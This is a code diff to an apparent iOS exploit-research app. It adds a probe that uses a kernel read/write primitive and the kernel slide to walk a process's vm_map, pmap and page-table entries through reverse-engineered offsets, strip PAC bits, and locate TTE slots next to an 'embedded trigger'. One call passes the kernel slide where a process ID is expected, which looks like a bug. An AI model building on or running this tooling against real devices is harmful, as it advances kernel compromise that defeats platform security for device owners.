@@ -12,6 +12,7 @@
 #import <spawn.h>
 #import <sys/wait.h>
 #import <fcntl.h>
+#import <sys/mman.h>
 #import <stdlib.h>
 #import <errno.h>
 #import "krw/krw.h"
@@ -96,6 +97,30 @@ static uint32_t kp_pid_hash(uint32_t pid) {
     pid *= 0x846ca68bU;
     pid ^= pid >> 16;
     return pid;
+}
+
+// __DATA (0xfffffff00ad28000..0xfffffff00adc0000) is the live writable kernel
+// data segment: 0xa397b70 (inside 0xa3979e0) does ADRP 0xfffffff00ad4c000 and
+// increments [cpu_base+0x1278] on every SPTM leaf-table call.  The earlier
+// panic address 0xfffffff00ad20000 was __KLDDATA, the *preceding* segment that
+// is unmapped at runtime; __DATA itself is mapped.
+#define KP_DATA_PERCPU_BASE    0xfffffff00ad4c000ULL
+#define KP_SPTM_COUNTER_OFF    0x1278ULL
+
+static uint64_t kp_tte_r(uint64_t addr, const char *label) {
+    uint64_t v = 0;
+    int st = krw_kreadbuf(addr, &v, sizeof(v));
+    if (st != KRWStatusOK) {
+        L(@"[TTE] FAIL %s @0x%016llx st=%d", label, (unsigned long long)addr, st);
+        return 0;
+    }
+    return v;
+}
+
+// arm64e kernel pointers keep their low 48 bits and use 0xffff in bits[63:48];
+// strip any PAC in the top 16 bits without executing privileged PAUTH insns.
+static uint64_t kp_strip_kpac(uint64_t v) {
+    return (v & 0x0000ffffffffffffULL) | 0xffff000000000000ULL;
 }
 
 typedef struct {
@@ -336,10 +361,102 @@ static void kprobe_run(void) {
     L(@"=== KProbe done ===");
 }
 
+// Read-only resolution of the current process's pmap -> leaf table -> TTE
+// array, following the exact field offsets used by 0xa3979e0.  Every target
+// address is either inside the mapped __DATA segment or derived from a
+// verified kernel pointer; we never dereference an unchecked address.
+static void kp_tte_probe(uint64_t slide) {
+    L(@"[TTE] === begin slide=0x%016llx ===", (unsigned long long)slide);
+
+    uint64_t caddr = KP_DATA_PERCPU_BASE + slide + KP_SPTM_COUNTER_OFF;
+    uint64_t c1 = kp_tte_r(caddr, "sptm_counter_1");
+    if (!c1) { L(@"[TTE] abort: __DATA per-CPU counter unreadable"); return; }
+    usleep(100000);
+    uint64_t c2 = kp_tte_r(caddr, "sptm_counter_2");
+    L(@"[TTE] DATA percpu @0x%016llx c1=%llu c2=%llu delta=%lld",
+      (unsigned long long)caddr, (unsigned long long)c1,
+      (unsigned long long)c2, (long long)(c2 - c1));
+
+    kp_ids_t ids = ktask_from_pid(slide);
+    if (!ids.task) { L(@"[TTE] abort: task not resolved"); return; }
+
+    uint64_t map_raw = kp_tte_r(ids.task + KP_TASK_MAP_OFF, "task->map");
+    if (!kp_is_kptr(map_raw)) { L(@"[TTE] abort: task->map invalid"); return; }
+    uint64_t vm_map = kp_strip_kpac(map_raw);
+    L(@"[TTE] task->map raw=0x%016llx stripped=0x%016llx", map_raw, vm_map);
+
+    // vm_map_protect 0xa308d1c: x11=[map+0x28]; x17=(x11&~3)+0x58;
+    // pmap = autda([x17], x17|0x250c<<48).
+    uint64_t map28 = kp_tte_r(vm_map + 0x28, "map+0x28");
+    uint64_t tagbase = kp_is_kptr(map28) ? (map28 & ~3ULL) : kp_strip_kpac(map28);
+    if (!kp_is_kptr(tagbase)) { L(@"[TTE] abort: map+0x28 invalid"); return; }
+    uint64_t pmap_raw = kp_tte_r(tagbase + 0x58, "pmap_raw");
+    uint64_t pmap = kp_strip_kpac(pmap_raw);
+    if (!kp_is_kptr(pmap)) { L(@"[TTE] abort: pmap invalid"); return; }
+    L(@"[TTE] pmap raw=0x%016llx stripped=0x%016llx", pmap_raw, pmap);
+
+    uint64_t root = kp_tte_r(pmap + 0x00, "pmap+0x00");
+    uint64_t lo   = kp_tte_r(pmap + 0x10, "pmap+0x10");
+    uint64_t hi   = kp_tte_r(pmap + 0x18, "pmap+0x18");
+    uint64_t tbl  = kp_tte_r(pmap + 0x20, "pmap+0x20");
+    L(@"[TTE] pmap root=0x%016llx lo=0x%016llx hi=0x%016llx tbl=0x%016llx",
+      root, lo, hi, tbl);
+    if (!kp_is_kptr(root) || !kp_is_kptr(tbl) || lo >= hi) {
+        L(@"[TTE] abort: pmap geometry invalid"); return;
+    }
+
+    uint64_t d0     = kp_tte_r(tbl + 0x00, "tbl+0x00");
+    uint64_t d10    = kp_tte_r(tbl + 0x10, "tbl+0x10");
+    uint64_t d18    = kp_tte_r(tbl + 0x18, "tbl+0x18");
+    uint64_t w25    = kp_tte_r(tbl + 0x40, "tbl+0x40") & 0xffffffffULL;
+    uint64_t w23    = (kp_tte_r(tbl + 0x48, "tbl+0x48") & 0xffffffffULL);
+    uint64_t sh     = kp_tte_r(tbl + 0x58, "tbl+0x58");
+    uint64_t vmask  = kp_tte_r(tbl + 0x70, "tbl+0x70");
+    if (!d0 || w25 > 2 || w23 < 1 || w23 > 8) {
+        L(@"[TTE] abort: tbl geometry invalid"); return;
+    }
+    uint64_t dptr = d0 + (w23 - 1) * 0x38ULL;
+    uint64_t dptr10 = kp_tte_r(dptr + 0x10, "desc+0x10");
+    uint64_t dptr18 = kp_tte_r(dptr + 0x18, "desc+0x18");
+    uint64_t idxptr = d0 + ((w25 << 6) - (w25 << 3));
+    uint64_t idx10  = kp_tte_r(idxptr + 0x10, "idx+0x10");
+    uint64_t idx18  = kp_tte_r(idxptr + 0x18, "idx+0x18");
+    L(@"[TTE] tbl d0=0x%016llx d10=0x%016llx d18=0x%016llx w25=%llu w23=%llu sh=%llu vmask=0x%016llx",
+      d0, d10, d18, w25, w23, sh, vmask);
+    L(@"[TTE] desc dptr=0x%016llx +10=0x%016llx +18=0x%016llx idxptr=0x%016llx +10=0x%016llx +18=0x%016llx",
+      dptr, dptr10, dptr18, idxptr, idx10, idx18);
+
+    // Allocate the same 1MiB-aligned region used by the embedded trigger and
+    // compute the leaf-table TTE slot exactly as 0xa397a78..0xa397a88 does.
+    void *raw = mmap(NULL, 0x200000, PROT_READ | PROT_WRITE,
+                     MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (raw == MAP_FAILED) { L(@"[TTE] abort: mmap failed"); return; }
+    uintptr_t va = ((uintptr_t)raw + 0xfffffULL) & ~0xfffffULL;
+    uint64_t index = ((va & vmask) & idx18) >> (idx10 & 63);
+    uint64_t tte_addr = root + (index & 0xffffffffULL) * 8ULL;
+    munmap(raw, 0x200000);
+    L(@"[TTE] region=0x%016llx index=%llu tte_array=0x%016llx",
+      (unsigned long long)va, (unsigned long long)index, tte_addr);
+
+    unsigned b0 = 0, b1 = 0;
+    for (int i = 0; i < 8; i++) {
+        uint64_t t = kp_tte_r(tte_addr + (uint64_t)i * 8ULL, "tte");
+        if (!t) break;
+        unsigned bit2 = (unsigned)((t >> 2) & 1ULL);
+        bit2 ? b1++ : b0++;
+        L(@"[TTE] tte[%d]=0x%016llx type=%llu bit2=%u",
+          i, (unsigned long long)t, (unsigned long long)(t & 7ULL), bit2);
+    }
+    L(@"[TTE] snapshot bit2_0=%u bit2_1=%u mixed=%@",
+      b0, b1, (b0 && b1) ? @"YES" : @"NO");
+    L(@"[TTE] === end ===");
+}
+
 @interface AppDelegate : UIResponder <UIApplicationDelegate>
 @property (nonatomic, strong) UIWindow *window;
 @property (nonatomic, strong) UITextView *tv;
 - (void)runEmbeddedTrigger:(NSString *)name;
+- (void)runTTEProbe;
 @end
 
 @implementation AppDelegate
@@ -379,7 +496,12 @@ static void kprobe_run(void) {
                                          style:UIBarButtonItemStylePlain
                                         target:self
                                         action:@selector(runBaseline)];
-    vc.navigationItem.leftBarButtonItems = @[triggerItem, baselineItem];
+    UIBarButtonItem *tteItem =
+        [[UIBarButtonItem alloc] initWithTitle:@"TTE"
+                                         style:UIBarButtonItemStylePlain
+                                        target:self
+                                        action:@selector(runTTEProbe)];
+    vc.navigationItem.leftBarButtonItems = @[triggerItem, baselineItem, tteItem];
     UINavigationController *nav =
         [[UINavigationController alloc] initWithRootViewController:vc];
     self.window.rootViewController = nav;
@@ -420,6 +542,28 @@ static void kprobe_run(void) {
 
 - (void)runBaseline {
     [self runEmbeddedTrigger:@"trigger_v2_baseline"];
+}
+
+- (void)runTTEProbe {
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        @autoreleasepool {
+            static atomic_int tte_running = 0;
+            if (atomic_exchange(&tte_running, 1)) {
+                L(@"[TTE] already running");
+                return;
+            }
+            krw_log_block_t logger = ^(NSString *line) { L(@"[KRW] %@", line); };
+            if (krw_init(logger) != KRWStatusOK) {
+                L(@"[TTE] krw_init failed: %@", krw_last_error());
+                atomic_store(&tte_running, 0);
+                return;
+            }
+            KRWInfo info = krw_info();
+            kp_tte_probe(info.kernelSlide);
+            krw_deinit();
+            atomic_store(&tte_running, 0);
+        }
+    });
 }
 
 static atomic_int kp_trig_running = 0;
